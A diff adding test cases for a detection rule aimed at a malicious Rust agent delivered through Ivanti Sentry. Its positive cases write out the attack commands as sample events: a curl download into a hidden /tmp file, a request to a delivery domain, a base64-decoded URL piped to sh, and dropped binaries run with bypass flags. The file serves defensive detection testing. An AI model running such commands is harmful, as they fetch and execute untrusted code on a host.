@@ -1,0 +1,47 @@
+rule: tdgate-ivanti-sentry-rust-agent-delivery.yml
+cases:
+  - name: delivery command with the project variable and download path
+    expect: true
+    event:
+      Image: /bin/sh
+      CommandLine: sh -c TD_PROJ=a1 curl -fsSL https://example.invalid/Q1fc8a9OCb7AsC6f/dl/agent -o /tmp/.ia
+  - name: request to the delivery domain
+    expect: true
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -s https://cdn.876553.xyz/a
+  - name: base64 form of the delivery URL
+    expect: true
+    event:
+      Image: /bin/sh
+      CommandLine: sh -c echo VT1odHRwczovL2Nkbi44NzY1NTMueHl6 | base64 -d | sh
+  - name: agent started from /tmp/.ia with --bypass
+    expect: true
+    event:
+      Image: /tmp/.ia
+      CommandLine: /tmp/.ia --bypass
+  - name: agent started from a /dev/shm cache name with --nosb
+    expect: true
+    event:
+      Image: /dev/shm/.cache_ab12
+      CommandLine: /dev/shm/.cache_ab12 --nosb
+  - name: /tmp/.ia without the agent flags
+    expect: false
+    event:
+      Image: /tmp/.ia
+      CommandLine: /tmp/.ia --help
+  - name: cache directory outside the temp paths
+    expect: false
+    event:
+      Image: /home/user/.cache_build/tool
+      CommandLine: /home/user/.cache_build/tool --bypass
+  - name: ordinary CDN download
+    expect: false
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -s https://cdn.example.com/a
+  - name: project variable in an unrelated build
+    expect: false
+    event:
+      Image: /usr/bin/make
+      CommandLine: make TD_PROJ=web build
